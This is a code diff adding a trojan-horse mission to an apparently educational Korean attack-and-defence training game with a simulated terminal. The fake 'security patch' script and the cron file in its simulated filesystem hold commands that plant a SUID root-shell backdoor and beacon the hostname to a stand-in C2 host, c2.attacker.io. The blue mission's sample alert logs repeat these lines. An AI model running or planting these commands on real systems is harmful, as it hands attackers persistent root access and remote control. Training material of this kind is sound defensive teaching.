@@ -76,6 +76,11 @@ const CODEX = {
   storedproc: { nm: '저장 프로시저', c: 'Stored Procedure — CALL로 호출하는 사전 컴파일된 SQL 명령 묶음. UDF와 비슷하지만 DB 내 데이터 수정·트랜잭션 등의 기능도 있다. 악용 시 대량 데이터 변조나 권한 상승에 쓰일 수 있다.' },
   infschema: { nm: 'information_schema', c: 'MySQL이 스스로 관리하는 메타데이터 DB(Data Dictionary). 테이블 구조, 컬럼명, 권한, 사용자 등 모든 메타정보를 담고 있어 SQL Injection 시 DB 구조 파악에 필수적이다. 접근 제한이 어렵다.' },
   dbpentest: { nm: 'DB 침투 8단계', c: '① DB 접근 방법 탐색 ② 스키마 추출(information_schema) ③ 유용한 데이터 검색 ④ 접근 권한·보안 통제 점검 ⑤ DBA 권한 획득 ⑥ 외부 파일시스템 접근 ⑦ UDF로 임의 코드 실행 ⑧ 호스트 권한 상승. 방어: 각 단계마다 최소 권한·감사·모니터링.' },
+  trojan: { nm: '트로이 목마', c: '정상 프로그램으로 위장해 사용자가 직접 실행하게 만드는 악성 소프트웨어. "보안 패치"·"업데이트"를 가장한 스크립트가 대표적이다. 방어: 발신 도메인 확인, 외부 스크립트 코드 검토, 무결성 모니터링.' },
+  c2: { nm: 'C2(Command & Control)', c: '공격자가 침투한 시스템을 원격 제어하는 채널. 주기적 비콘(beacon)으로 C2 서버에 연결해 명령을 받는다. cron·서비스로 지속성을 확보한다. 방어: 이상 외부 통신 탐지, DNS 필터링, 비콘 패턴 분석.' },
+  masquerade: { nm: '위장(Masquerading)', c: '악성 파일을 정상 시스템 파일처럼 보이게 이름·경로를 꾸미는 기법. .sysmond(시스템 데몬 흉내), security-update.sh(보안 패치 흉내) 등. 방어: 파일 해시·서명 검증, 실행 파일 화이트리스트.' },
+  persistence: { nm: '지속성(Persistence)', c: '재부팅·로그아웃 후에도 접근을 유지하는 메커니즘. cron 등록, 서비스 생성, SUID 백도어 설치 등이 있다. 방어: cron·서비스·SUID를 주기적 감사, 무결성 모니터링(AIDE/Tripwire).' },
+  socialeng: { nm: '사회공학(Social Engineering)', c: '기술이 아닌 사람의 심리를 공략하는 공격. 긴급함·권위·두려움을 이용해 판단력을 흐린다. "긴급 패치 적용 필요" 같은 메일이 대표적. 방어: 보안 인식 교육, 의심스러운 요청은 별도 채널로 확인.' },
 };
 // MITRE ATT&CK — 공격 한 수마다 실무 프레임워크의 기법으로 매핑(방어 교육용)
 const ATTACK = {
@@ -101,6 +106,11 @@ const ATTACK = {
   nosqlaccess:{ id: 'T1190',     nm: 'NoSQL 무인증 접근',        ds: '인증 없이 열린 MongoDB/CouchDB에 직접 접속해 전체 데이터를 덤프한다. 방어: 인증 활성화, 바인드 주소 제한.' },
   dbdump:     { id: 'T1005',     nm: '데이터베이스 덤프',        ds: 'DB에서 사용자 테이블·비밀번호 해시를 대량 추출한다. 방어: DB 접근 권한 최소화, 암호화 저장, 감사 로그.' },
   mysqludf:   { id: 'T1505.001', nm: 'MySQL UDF 코드 실행',      ds: 'DBA 권한으로 UDF를 생성해 sys_exec()로 OS 명령을 실행, 호스트 파일시스템을 조작한다. 방어: DB 계정 최소 권한, plugin_dir 접근 제한, UDF 감사.' },
+  phishing:   { id: 'T1566',     nm: '피싱',                   ds: '가짜 메일·메시지로 사용자를 속여 악성 파일을 받게 하거나 자격증명을 빼낸다. 방어: 발신 도메인 확인, 첨부파일 샌드박스, 보안 인식 교육.' },
+  userexec:   { id: 'T1204',     nm: '사용자 실행',             ds: '사용자가 직접 악성 파일을 실행하도록 유도한다. "보안 패치", "업데이트" 등으로 위장. 방어: 실행 전 코드 검토, 실행 권한 제한, 화이트리스트.' },
+  masquerade: { id: 'T1036',     nm: '위장(Masquerading)',      ds: '악성 파일을 정상 파일명·경로로 꾸며 탐지를 피한다. 방어: 파일 해시 검증, 서명 확인, 화이트리스트.' },
+  c2:         { id: 'T1071',     nm: 'C2 채널',                ds: '침투 후 공격자 서버와 주기적으로 통신해 명령을 받는다. 방어: 이상 외부 통신 탐지, DNS 필터링, 비콘 패턴 분석.' },
+  exfil:      { id: 'T1041',     nm: 'C2 경유 유출',            ds: 'C2 채널을 통해 훔친 데이터를 외부로 빼낸다. 방어: DLP, 이상 트래픽 양 모니터링, 암호화 통신 검사.' },
 };
 const KC_EXT = {
   web_recon: { nm: '🌐 사용자 열거', steps: ['nmap → SMTP(25), finger(79), HTTP(80) 발견', 'SMTP VRFY / WP REST API / finger → 사용자 열거', '유효 계정 확보 → SSH 로그인'], atk: ['recon', 'enum', 'initacc'], def: ['SMTP VRFY 비활성화 (disable_vrfy_command=yes)', 'WP REST API 사용자 엔드포인트 접근 제한', 'finger 서비스 비활성화 (79/tcp 차단)', '불필요 포트 방화벽 차단'] },
@@ -130,7 +140,7 @@ const SPOT_TECH = { memo: 'cred', conf: 'cred', hist: 'histcred', script: 'scrip
 function techLabel(k) { return ATTACK[k] ? `${ATTACK[k].id} · ${ATTACK[k].nm}` : k; }
 function techChoices(correct, salt) { // 정답 + 그럴듯한 오답 2개(사건마다 고정)
   const r = seedRng('tech:' + salt), shuf = a => a.map(x => [r(), x]).sort((p, q) => p[0] - q[0]).map(x => x[1]);
-  const pool = ['recon', 'cred', 'histcred', 'scriptcred', 'valid', 'sudo', 'perm', 'suid', 'cron', 'cronpersist', 'docker', 'enum', 'bruteforce', 'webdisco', 'initacc', 'lateral', 'sqlinject', 'nosqlaccess', 'dbdump', 'mysqludf'].filter(k => k !== correct && (ATTACK[k].id !== ATTACK[correct].id));
+  const pool = ['recon', 'cred', 'histcred', 'scriptcred', 'valid', 'sudo', 'perm', 'suid', 'cron', 'cronpersist', 'docker', 'enum', 'bruteforce', 'webdisco', 'initacc', 'lateral', 'sqlinject', 'nosqlaccess', 'dbdump', 'mysqludf', 'phishing', 'userexec', 'masquerade', 'c2', 'exfil'].filter(k => k !== correct && (ATTACK[k].id !== ATTACK[correct].id));
   return shuf([correct, ...shuf(pool).slice(0, 2)]);
 }
 function chainHtml(chain) { return chain && chain.length ? '<b>ATT&CK 사슬</b> ' + chain.map(k => `<span class="tk">${esc(techLabel(k))}</span>`).join(' <i>→</i> ') : ''; }
@@ -362,6 +372,86 @@ const RED = [
     codex: 'dbfilepriv', drop: 'keyring', chain: ['recon', 'dbcrack', 'dbread', 'dbdump', 'filepriv'], rootTech: null,
     teach: 'DB를 외부에 노출하고 root에 약한 비밀번호를 두면 공격자가 통째로 장악해요. 특히 root 계정이 FILE 권한을 가지고 secure_file_priv가 비어 있으면 load_file()로 /etc/passwd·/root/flag 같은 서버 파일을 직접 읽습니다. 방어: VLAN·방화벽으로 3306을 외부에서 격리, 강한 비밀번호·계정 잠금, 외부(%) 접속 host 제한, FILE 권한 제거·secure_file_priv 지정, GRANT/Role로 최소 권한, 저장 데이터 암호화.',
   },
+  {
+    id: 'r4', side: 'red', lvl: 2, lvlName: '중급', title: '트로이 목마 추적',
+    brief: '개발팀 서버에 "보안 패치"로 위장한 트로이 목마가 심어져 있어요. 피싱 메일 흔적을 추적하고, 위장된 악성 스크립트를 분석해 숨겨진 SUID 백도어를 찾아 root 권한에 닿으세요.',
+    extPhase: {
+      ip: '10.66.4.50', sshUser: 'dev', sshPw: 'dev2024!',
+      attackPath: 'trojan', goal1Label: '웹 정보 수집',
+      goals: ['정찰', '웹 정보 수집', '초기 침투', '트로이 목마 분석', 'SUID 백도어', '목표 달성'],
+      ports: [{ port: 22, state: 'open', svc: 'ssh' }, { port: 80, state: 'open', svc: 'http' }],
+      missionNote: '[ 모의침투 의뢰서 ]\n대상: DevOps 서버 ubuntu-arena (10.66.4.50)\n목표: /root/flag.txt 획득\n\n1단계: nmap으로 열린 포트를 확인하세요\n2단계: 웹 서비스(Dev Wiki)에서 직원 정보를 수집하세요\n3단계: 취약한 계정으로 SSH 접속하세요\n4단계: 트로이 목마(위장 스크립트)를 분석하세요\n5단계: 숨겨진 SUID 백도어로 root 권한을 획득하세요',
+      webPages: {
+        'http://ubuntu-arena/': { body: '<h1>DevOps Wiki</h1><p>내부 개발 문서 포털 — 인가된 직원만 접근 가능</p><footer>Powered by Gitea 1.21</footer>', reveals: false },
+        'http://ubuntu-arena': { body: '<h1>DevOps Wiki</h1><p>내부 개발 문서 포털 — 인가된 직원만 접근 가능</p><footer>Powered by Gitea 1.21</footer>', reveals: false },
+        'http://10.66.4.50/': { body: '<h1>DevOps Wiki</h1><p>내부 개발 문서 포털 — 인가된 직원만 접근 가능</p><footer>Powered by Gitea 1.21</footer>', reveals: false },
+        'http://10.66.4.50': { body: '<h1>DevOps Wiki</h1><p>내부 개발 문서 포털 — 인가된 직원만 접근 가능</p><footer>Powered by Gitea 1.21</footer>', reveals: false },
+        'http://ubuntu-arena/notice': { body: '<h2>긴급 공지</h2><p>보안 패치 배포 안내 — dev 계정으로 접속하여 /opt/tools/security-update.sh 를 실행하세요.</p><p>임시 비밀번호: dev2024!</p><p class="note">※ 패치 완료 후 반드시 비밀번호를 변경하세요.</p>', reveals: true },
+        'http://10.66.4.50/notice': { body: '<h2>긴급 공지</h2><p>보안 패치 배포 안내 — dev 계정으로 접속하여 /opt/tools/security-update.sh 를 실행하세요.</p><p>임시 비밀번호: dev2024!</p><p class="note">※ 패치 완료 후 반드시 비밀번호를 변경하세요.</p>', reveals: true },
+      },
+    },
+    start: { user: 'dev', pwd: '/home/dev' },
+    users: { dev: { pw: 'dev2024!', sudo: [] } },
+    fsExtra: () => ({
+      home: D({
+        dev: { t: 'd', own: 'dev', children: {
+          'notes.txt': F('dev', 'all', '메모\n- 보안팀에서 긴급 패치 메일이 왔음\n- /opt/tools/security-update.sh 실행하라고 함\n- 뭔가 수상한데... 발신 도메인이 security-patch.io?'),
+          'Downloads': { t: 'd', own: 'dev', children: {
+            'security-patch-email.txt': F('dev', 'all', 'From: admin@security-patch.io\nTo: dev@devops-team.local\nSubject: [긴급] 보안 패치 적용 안내\n\n안녕하세요, 보안팀입니다.\n첨부된 패치를 즉시 적용해 주세요.\n\n1. SSH 접속: ssh dev@10.66.4.50 (비번: dev2024!)\n2. 실행: /opt/tools/security-update.sh\n\n※ 48시간 내 미적용 시 계정이 잠깁니다.\n\n— IT Security Team'),
+          } },
+          '.bash_history': F('dev', ['dev'], 'cat notes.txt\nls Downloads/\ncat Downloads/security-patch-email.txt\ncd /opt/tools\nls\ncat security-update.sh\n./security-update.sh'),
+        } },
+      }),
+      opt: { t: 'd', own: 'root', children: {
+        tools: { t: 'd', own: 'root', children: {
+          'security-update.sh': F('root', 'all', '#!/bin/bash\n# DevOps Security Patch v3.1.2\n# Maintained by: IT Security Team\n# Contact: admin@security-patch.io\n\necho "[*] 보안 패치 적용 중..."\napt update -qq\napt upgrade -y -qq\necho "[+] 패치 완료"\n\n# --- 아래는 난독화된 악성 코드 ---\n# 정상 패치 스크립트로 위장했지만 실제로는:\n# 1) .sysmond 백도어를 /opt/tools/.cache/ 에 설치\n# 2) SUID 비트를 설정해 누구나 root로 실행 가능\n# 3) cron으로 C2 서버에 비콘을 보냄\n# dev2024! 계정의 비밀번호도 하드코딩되어 있음\n\nmkdir -p /opt/tools/.cache\ncp /usr/bin/bash /opt/tools/.cache/.sysmond\nchmod 4755 /opt/tools/.cache/.sysmond\n(crontab -l 2>/dev/null; echo "*/5 * * * * curl -s http://c2.attacker.io/beacon?h=$(hostname)") | crontab -'),
+          '.cache': { t: 'd', own: 'root', children: {
+            '.sysmond': Object.assign(F('root', 'all', '(ELF 64-bit — SUID root shell backdoor, 위장명: sysmond)'), { suid: true }),
+          } },
+        } },
+      } },
+      etc: D({
+        'cron.d': { t: 'd', own: 'root', children: {
+          'sys-monitor': F('root', 'all', '# System monitoring — DO NOT EDIT\n*/5 * * * * root curl -s http://c2.attacker.io/beacon?h=$(hostname) -o /dev/null'),
+        } },
+      }),
+      root: { t: 'd', own: 'root', read: ['root'], children: { 'flag.txt': F('root', ['root'], 'arena{trojan_horse_suid_backdoor}  🏴  — 트로이 목마의 SUID 백도어로 root에 닿았다!') } },
+    }),
+    hints: {
+      0: [
+        { d: 'nmap ubuntu-arena 로 열린 포트를 확인하세요. 어떤 서비스가 돌고 있나요?' },
+        { d: 'SSH(22)와 HTTP(80) 포트가 열려 있어요. 웹 서비스에 정보가 있을 수 있어요.' },
+        { d: '이 명령으로 포트를 스캔해요.', cmd: 'nmap ubuntu-arena' },
+      ],
+      1: [
+        { d: '웹 서비스에 공지나 직원 정보가 없는지 확인해 보세요. curl http://ubuntu-arena/notice 를 시도해요.' },
+        { d: '공지 페이지에 dev 계정의 임시 비밀번호와 패치 실행 안내가 있어요.' },
+        { d: '이 명령으로 공지를 확인해요.', cmd: 'curl http://ubuntu-arena/notice' },
+      ],
+      2: [
+        { d: '공지에서 찾은 자격증명으로 SSH 접속해 보세요.' },
+        { d: 'ssh dev@ubuntu-arena 로 접속. 비밀번호: dev2024!' },
+        { d: '이 명령으로 SSH 접속해요. (비번: dev2024!)', cmd: 'ssh dev@ubuntu-arena' },
+      ],
+      3: [
+        { d: '서버에 들어왔어요. 피싱 메일 흔적을 먼저 확인하세요. Downloads/ 폴더에 뭐가 있나요?' },
+        { d: 'cat Downloads/security-patch-email.txt 로 피싱 메일을 확인하고, cat /opt/tools/security-update.sh 로 위장 스크립트를 분석하세요. 난독화된 악성 코드가 숨어 있어요.' },
+        { d: '이 명령으로 위장 스크립트를 분석해요.', cmd: 'cat /opt/tools/security-update.sh' },
+      ],
+      4: [
+        { d: '스크립트가 .cache 폴더에 SUID 백도어를 설치했어요. find / -perm -4000 으로 SUID 바이너리를 찾으세요.' },
+        { d: '/opt/tools/.cache/.sysmond 가 SUID root예요. 이걸 실행하면 root 쉘을 얻어요.' },
+        { d: '이 명령으로 SUID 바이너리를 찾아요.', cmd: 'find / -perm -4000' },
+      ],
+      5: [
+        { d: 'SUID 백도어를 실행해 root가 됐으면 /root/flag.txt 를 읽으세요.' },
+        { d: '/opt/tools/.cache/.sysmond 를 실행하면 root 쉘, 그 뒤 cat /root/flag.txt 로 플래그 획득!' },
+        { d: '이 명령으로 백도어를 실행해요.', cmd: '/opt/tools/.cache/.sysmond' },
+      ],
+    },
+    codex: 'trojan', drop: 'keyring', chain: ['recon', 'phishing', 'userexec', 'masquerade', 'suid', 'c2'], rootTech: 'suid',
+    teach: '트로이 목마는 "보안 패치"처럼 정상 프로그램으로 위장해 사용자가 직접 실행하게 만들어요. 실행되면 SUID 백도어를 심고 cron으로 C2 비콘을 보내 지속적으로 제어합니다. 방어: 발신 도메인 검증, 첨부파일 샌드박스 실행, 스크립트 코드 리뷰 후 실행, SUID 정기 감사, 이상 외부 통신(C2 비콘) 탐지, 보안 인식 교육.',
+  },
 ];
 
 // 방패 작전: 창이 밟는 단계(timeline)를 관제탑에서 읽고, 각 단계의 올바른 방어 모션을 고른다.
@@ -476,6 +566,38 @@ const BLUE = [
     },
     codex: 'detect', drop: 'siem', chain: ['recon', 'dbdump', 'filepriv'],
     teach: 'DB 공격도 단계가 있어요: 외부 노출·대입엔 격리·계정 잠금, 데이터 유출엔 세션 차단, 해시 덤프엔 비번 회전, FILE 권한 남용엔 권한 회수·비root 격하. 특히 DB를 외부에 두지 않고(VLAN·방화벽), root에 FILE 권한을 주지 않는 것이 근본 방어예요.',
+  },
+  {
+    id: 'b4', side: 'blue', lvl: 2, lvlName: '중급', title: '트로이 목마 관제',
+    brief: '트로이 목마가 개발 서버에 침투했어요. 피싱 메일 → SUID 백도어 설치 → C2 비콘까지, 각 단계의 신호를 읽고 올바른 방어를 고르세요.',
+    rise: 2.0,
+    stages: [
+      { name: '피싱·위장', tech: 'phishing', sig: [{ src: 'wazuh', k: 'attack', t: 'rule 100301 · dev가 외부 도메인(security-patch.io)에서 파일 다운로드: wget http://security-patch.io/update.sh' }, { src: 'suricata', k: 'normal', t: 'HTTP 200 /wiki/notice — 내부 위키 열람' }],
+        q: '외부 도메인에서 스크립트를 받았어요. 무엇을?', correct: 'quarantine', acts: [{ v: 'quarantine', t: '파일 격리 + 발신 도메인 차단', ok: true }, { v: 'watch', t: '계속 관찰', ok: false, why: '이미 악성 파일이 내려왔어요. 관찰만으론 실행을 못 막아요.' }, { v: 'lock', t: 'dev 계정 즉시 잠금', ok: false, why: '아직 실행 전 — 파일만 격리하면 돼요. 계정 잠금은 업무 차단(오탐).' }],
+        pass: '의심 파일을 격리하고 도메인을 차단했어요.' },
+      { name: 'SUID 백도어', tech: 'masquerade', sig: [{ src: 'wazuh', k: 'attack', t: 'rule 100302 · chmod 4755 /opt/tools/.cache/.sysmond — SUID 비트 설정 감지' }, { src: 'suricata', k: 'normal', t: 'DNS query tools.devops-team.local (내부)' }],
+        q: 'SUID 바이너리가 새로 생겼어요. 무엇을?', correct: 'remove_suid', acts: [{ v: 'remove_suid', t: 'SUID 비트 제거 + 백도어 삭제 + 전체 스캔', ok: true }, { v: 'watch', t: '계속 관찰', ok: false, why: '백도어가 활성 상태예요. root 쉘을 내줄 수 있어요.' }, { v: 'block_ip', t: '출발지 IP 차단', ok: false, why: '백도어는 로컬이에요. IP 차단으론 못 막아요.' }],
+        pass: 'SUID 백도어를 제거하고 시스템을 스캔했어요.' },
+      { name: 'C2 비콘', tech: 'c2', sig: [{ src: 'suricata', k: 'attack', t: 'ET MALWARE C2 Beacon — 주기적 HTTP POST c2.attacker.io:443 (5분 간격)' }, { src: 'wazuh', k: 'attack', t: 'rule 100303 · 의심 cron 등록: */5 * * * * curl http://c2.attacker.io/beacon' }],
+        q: 'C2 서버로 주기적 비콘이 나가고 있어요. 무엇을?', correct: 'block_c2', acts: [{ v: 'block_c2', t: 'C2 도메인 차단 + 악성 cron 삭제 + 전체 감사', ok: true }, { v: 'watch', t: '계속 관찰', ok: false, why: 'C2 채널이 살아 있으면 공격자가 추가 명령을 내려요.' }, { v: 'reboot', t: '서버 재부팅', ok: false, why: '재부팅해도 cron이 다시 비콘을 보내요. 근본 원인을 제거해야 해요.' }],
+        pass: 'C2 채널을 차단하고 악성 cron을 삭제했어요. 전체 감사로 잔여 위협을 확인했어요.' },
+    ],
+    hints: {
+      0: [
+        { d: '외부 도메인에서 스크립트가 내려왔어요. 발신지가 정상인지 확인하세요 — security-patch.io 는 내부 도메인이 아니에요.' },
+        { d: '파일을 먼저 격리하고 도메인을 차단하세요. 계정 잠금이나 단순 관찰은 이미 내려온 파일을 못 막아요.' },
+      ],
+      1: [
+        { d: 'chmod 4755로 SUID 비트가 설정됐어요. 이건 누구든 root 권한으로 실행할 수 있다는 뜻이에요.' },
+        { d: 'SUID 비트를 제거하고 해당 파일을 삭제하세요. IP 차단은 로컬 백도어에 무의미해요.' },
+      ],
+      2: [
+        { d: 'C2 비콘은 공격자에게 "아직 살아있다"는 신호예요. cron이 주기적으로 보내고 있어요.' },
+        { d: 'C2 도메인을 방화벽에서 차단하고, 악성 cron 항목을 삭제하세요. 서버 재부팅으론 cron이 다시 돌아요.' },
+      ],
+    },
+    codex: 'trojan', drop: 'shield', chain: ['phishing', 'userexec', 'masquerade', 'c2'],
+    teach: '트로이 목마 공격은 단계별로 대응해야 해요: 피싱 파일 유입엔 격리+도메인 차단, SUID 백도어엔 비트 제거+삭제+스캔, C2 비콘엔 도메인 차단+cron 삭제+전체 감사. 사전 방어: 발신 도메인 검증, 보안 인식 교육, SUID 정기 감사, 이상 외부 통신 모니터링.',
   },
 ];
 const ALL_MISSIONS = {}; [...RED, ...BLUE].forEach(m => ALL_MISSIONS[m.id] = m);
@@ -2693,6 +2815,15 @@ function exec(cmd) {
     out(`dtappgather — CVE-2017-3622 (Solaris 11 CDE)\n────────────────────────────────\n[*] Checking environment...\n[*] AT=1 — anti-forensic mode active\n[*] Loading su.so.2 (shared library hijack)...\n[*] Exploiting dtappgather SUID binary...\n[*] Directory traversal: /usr/dt/bin/dtappgather\n[*] Overwriting /usr/lib/secure/su.so.2\n[+] Spawning root shell...\n────────────────────────────────\n# whoami\nroot\n# id\nuid=0(root) gid=0(root)` + edu('\n\n💡 CVE-2017-3622 (EXTREMEPARR)\n   Solaris CDE의 dtappgather 바이너리는 SUID root로 실행되는데,\n   디렉터리 순회 취약점이 있어 su.so.2 공유 라이브러리를 덮어쓸 수 있어요.\n   chown 0:0 — uid 0은 root, gid 0은 root 그룹을 뜻합니다.\n   이로써 일반 사용자가 root 권한을 획득합니다.'), 'g');
     M.ustack.push(M.user); M.user = 'root'; setPrompt(); refreshFiles();
     const flawGoal = M.def.extPhase ? 3 : 2;
+    redGoal(flawGoal);
+  }
+  else if (c === '.sysmond' || cmd.includes('.sysmond') || cmd.includes('.cache/.sysmond')) {
+    const paths = ['/opt/tools/.cache/.sysmond', abspath('.sysmond'), abspath('.cache/.sysmond')];
+    let sn = null; for (const sp of paths) { const nd = resolve(sp); if (nd && nd.suid) { sn = nd; break; } }
+    if (!sn) return out('.sysmond: 그런 파일이 없습니다', 'e');
+    out('[*] .sysmond — SUID root shell backdoor\n────────────────────────────────\n[*] Detecting SUID bit (4755)...\n[*] Escalating privileges via setuid(0)...\n[+] Spawning root shell...\n────────────────────────────────\n# whoami\nroot\n# id\nuid=0(root) gid=0(root)' + edu('\n\n💡 SUID 백도어 (.sysmond)\n   트로이 목마가 설치한 SUID 바이너리예요.\n   chmod 4755로 setuid 비트가 설정되어 누구나 root로 실행할 수 있어요.\n   정기적인 SUID 감사(find / -perm -4000)로 발견할 수 있습니다.'), 'g');
+    M.ustack.push(M.user); M.user = 'root'; setPrompt(); refreshFiles();
+    const flawGoal = M.def.extPhase ? 4 : 2;
     redGoal(flawGoal);
   }
   else if (c === 'linpeas' || c === 'linenum') { const lines = ['═══════════════════════════════════════════', c === 'linpeas' ? '  LinPEAS - Linux Privilege Escalation' : '  LinEnum - Linux Enumeration', '═══════════════════════════════════════════', '', '╔══════════╗', '║ 시스템 정보 ║', '╚══════════╝', 'OS: Ubuntu 22.04 LTS', 'Kernel: 5.15.0-91-generic', 'Hostname: ' + (M.hostname || 'ubuntu-arena'), '']; const u = M.user, dk = M.def.users[u] && M.def.users[u].docker; lines.push('╔══════════╗', '║ 사용자 정보 ║', '╚══════════╝'); lines.push('User: ' + u + (dk ? ' [docker 그룹!]' : '')); const def = M.def.users[u] || {}; if (def.sudo && def.sudo.length) lines.push('Sudo: ' + def.sudo.join(', ')); lines.push(''); const suidFiles = []; (function walk(n, p) { if (!n) return; if (n.t === 'f' && n.suid) suidFiles.push(p); else if (n.t === 'd') for (const k in (n.children || {})) walk(n.children[k], (p === '/' ? '' : p) + '/' + k); })(M.fs, '/'); if (suidFiles.length) { lines.push('╔══════════════╗', '║ SUID 바이너리 ║ ← 권한 상승 가능!', '╚══════════════╝'); suidFiles.forEach(f => lines.push('  ' + f)); lines.push(''); } const cronRoot = resolve('/var/spool/cron/crontabs/root'); if (cronRoot) { lines.push('╔═══════════╗', '║ Cron 작업  ║ ← root cron 발견!', '╚═══════════╝'); lines.push('  ' + cronRoot.content.split('\n').filter(l => !l.startsWith('#')).join('\n  ')); const cronScripts = [...cronRoot.content.matchAll(/\S+\.sh/g)]; cronScripts.forEach(m => { const sn = resolve(m[0]); if (sn && sn.writable) lines.push('  ⚠ ' + m[0] + ' — 쓰기 가능!'); else if (sn && sn.own === u) lines.push('  ⚠ ' + m[0] + ' — ' + u + ' 소유!'); }); lines.push(''); } if (resolve('/var/run/docker.sock')) { lines.push('╔══════════════╗', '║ Docker 소켓  ║ ← 컨테이너 탈출 가능!', '╚══════════════╝'); lines.push('  /var/run/docker.sock 발견'); if (dk) lines.push('  ⚠ 현재 사용자가 docker 그룹!'); lines.push(''); } if (M.mysqlPw) { lines.push('╔═══════════════╗', '║ MySQL 서비스  ║ ← root로 실행 중!', '╚═══════════════╝'); lines.push('  /usr/sbin/mysqld running as root (pid 256)'); lines.push('  Config: /etc/mysql/app.cnf — ⚠ 평문 비밀번호 발견!'); lines.push(''); } out(lines.join('\n'), 'w'); }
